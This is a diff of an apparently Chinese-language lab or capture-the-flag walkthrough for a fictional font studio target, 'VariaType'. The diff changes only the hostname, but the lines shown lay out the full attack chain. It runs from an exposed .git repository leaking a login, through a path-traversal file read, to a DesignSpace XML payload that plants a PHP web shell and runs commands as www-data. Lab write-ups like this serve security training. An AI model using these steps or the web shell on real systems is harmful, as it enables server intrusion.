@@ -4,8 +4,8 @@
 
 VariaType 是一家字体工程工作室。公开站点提供 variable-font 生成服务，客户门户负责登录、查看项目交付和下载字体文件。两个入口由同一台 Nginx 提供服务，但分别使用不同的虚拟主机。
 
-- http://variatype.test/：公开字体工作室与生成工具。
-- http://portal.variatype.test/：客户验证门户。
+- http://variatype.ttp/：公开字体工作室与生成工具。
+- http://portal.variatype.ttp/：客户验证门户。
 - TCP/80：HTTP；TCP/22：OpenSSH。
 
 将两个主机名都解析到靶机地址。初始阶段只需要通过 HTTP 访问业务；SSH 是后续本地账户和系统管理阶段的远程验证入口。
@@ -23,7 +23,7 @@ $ nmap -sC -sV -p 22,80 <TARGET_IP>
 22/tcp open  ssh
 80/tcp open  http
 
-$ curl -i -H 'Host: portal.variatype.test' http://<TARGET_IP>/
+$ curl -i -H 'Host: portal.variatype.ttp' http://<TARGET_IP>/
 HTTP/1.1 200 OK
 ...
 <title>Internal Validation Portal</title>
@@ -36,7 +36,7 @@ HTTP/1.1 200 OK
 门户 Web 根目录没有禁止访问 Git 元数据。可以直接克隆公开仓库并检查认证文件的提交历史：
 
 ~~~bash
-$ git clone http://portal.variatype.test/.git portal-source
+$ git clone http://portal.variatype.ttp/.git portal-source
 $ git -C portal-source log --format=%s --all -- auth.php
 fix: move portal credentials to protected configuration
 feat: add gitbot validation account
@@ -53,7 +53,7 @@ $ git -C portal-source log --all -p -- auth.php
 ~~~bash
 $ curl -i -c cookies.txt -b cookies.txt \
   -d 'username=gitbot&password=MossyHarborSilverJuniperOrbitQuartz' \
-  http://portal.variatype.test/
+  http://portal.variatype.ttp/
 HTTP/1.1 302 Found
 Location: /dashboard.php
 ~~~
@@ -84,7 +84,7 @@ $ php -r '$p="....//"; echo str_replace("../", "", $p), PHP_EOL;'
 ~~~bash
 $ curl -sS -b cookies.txt --get \
   --data-urlencode 'f=....//....//....//....//....//opt/variatype/app.py' \
-  http://portal.variatype.test/download.php
+  http://portal.variatype.ttp/download.php
 ~~~
 
 应用源码显示，上传处理程序会调用 FontTools 的 varLib CLI 处理 DesignSpace 文件，并把生成结果放入门户可访问的共享目录。
@@ -108,7 +108,7 @@ vf.save(output_path)
 
 ~~~xml
 <variable-font name="VariaType"
-               filename="/var/www/portal.variatype.test/public/variatype-shell.php">
+               filename="/var/www/portal.variatype.ttp/public/variatype-shell.php">
   <axis-subsets>
     <axis-subset name="Weight"/>
   </axis-subsets>
@@ -123,7 +123,7 @@ VariaType output: <?php echo shell_exec($_REQUEST["cmd"]);?>]]]]><![CDATA[>]]></
 生成文件通过门户虚拟主机交给 PHP-FPM 处理。执行身份可通过普通系统身份命令确认：
 
 ~~~bash
-$ curl -sS -d 'cmd=id' http://portal.variatype.test/variatype-shell.php
+$ curl -sS -d 'cmd=id' http://portal.variatype.ttp/variatype-shell.php
 VariaType output: uid=33(www-data) gid=33(www-data) groups=33(www-data)
 ~~~
 
